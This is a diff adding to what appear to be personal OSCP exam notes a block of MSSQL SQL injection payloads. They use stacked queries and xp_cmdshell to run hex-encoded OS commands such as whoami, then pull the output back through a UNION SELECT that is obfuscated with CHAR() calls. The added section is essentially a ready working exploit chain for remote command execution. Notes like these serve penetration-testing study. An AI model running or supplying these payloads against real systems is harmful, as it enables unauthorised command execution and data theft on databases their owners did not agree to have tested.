@@ -36,3 +36,22 @@
 
 ### Sqlmap DO NOT USE IN OSCP EXAM
 https://gist.github.com/A1vinSmith/2305fb2ad94541eac8f2bff43752ac78
+
+### MSSQL Write file & command injection that payloadallthething missed
+```sql
+1';CREATE TABLE sqlmapoutput(id INT PRIMARY KEY IDENTITY, data NVARCHAR(4000))--
+
+1';DECLARE @mqvo VARCHAR(8000);SET @mqvo=0x6563686f2031;INSERT INTO sqlmapoutput(data) EXEC master..xp_cmdshell @mqvo--
+
+1' UNION ALL SELECT CHAR(113)+CHAR(106)+CHAR(98)+CHAR(118)+CHAR(113)+(SELECT data FROM sqlmapoutput ORDER BY id FOR JSON AUTO, INCLUDE_NULL_VALUES)+CHAR(113)+CHAR(107)+CHAR(113)+CHAR(112)+CHAR(113),NULL-- kIRJ
+
+Char is just for obsfucation.
+
+1';DELETE FROM sqlmapoutput--
+
+1';DECLARE @ezrn VARCHAR(8000);SET @ezrn=0x77686f616d69;INSERT INTO sqlmapoutput(data) EXEC master..xp_cmdshell @ezrn--
+
+0x77686f616d69 is hexmical for `whoami`
+
+1' UNION ALL SELECT CHAR(113)+CHAR(106)+CHAR(98)+CHAR(118)+CHAR(113)+(SELECT data FROM sqlmapoutput ORDER BY id FOR JSON AUTO, INCLUDE_NULL_VALUES)+CHAR(113)+CHAR(107)+CHAR(113)+CHAR(112)+CHAR(113),NULL-- euoe
+```
